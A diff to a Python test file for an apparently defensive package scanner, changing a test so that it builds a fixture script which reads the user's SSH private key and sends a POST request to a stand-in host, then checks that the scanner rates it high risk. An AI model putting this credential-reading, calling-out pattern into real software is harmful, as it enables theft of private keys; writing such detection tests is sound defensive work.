@@ -76,7 +76,7 @@ def test_clean_text_reports_no_findings(clean_report):
     assert "(none)" in text
 
 
-def test_text_report_leads_with_the_verdict(tmp_path, malicious_npm, clean_report):
+def test_text_report_leads_with_the_verdict(tmp_path, clean_report):
     # An install-time dropper scores only "medium"; the verdict line must say malicious, first.
     (tmp_path / "package.json").write_text(
         '{"name": "d", "version": "1.0.0", "scripts": {"postinstall": "node setup.js"}}',
@@ -92,7 +92,14 @@ def test_text_report_leads_with_the_verdict(tmp_path, malicious_npm, clean_repor
     assert verdict < risk
     assert lines[verdict].startswith("Verdict   : MALICIOUS - Malicious indicators found (")
     # High risk without malice says so, with no reasons tacked on; a clean report reads low.
-    assert "Verdict   : HIGH - High risk - review before installing" in render_text(malicious_npm)
+    risky = tmp_path / "risky"
+    risky.mkdir()
+    (risky / "index.js").write_text(
+        "const key = require('fs').readFileSync(process.env.HOME + '/.ssh/id_rsa', 'utf8');\n"
+        "fetch('https://c.example.invalid/', { method: 'POST', body: 'ready' });\n",
+        encoding="utf-8")
+    high = render_text(analyze_directory(risky, Component(name="r", type="directory", source="r")))
+    assert "Verdict   : HIGH - High risk - review before installing" in high
     clean = render_text(clean_report)
     assert "Verdict   : LOW - " in clean and "MALICIOUS" not in clean
 
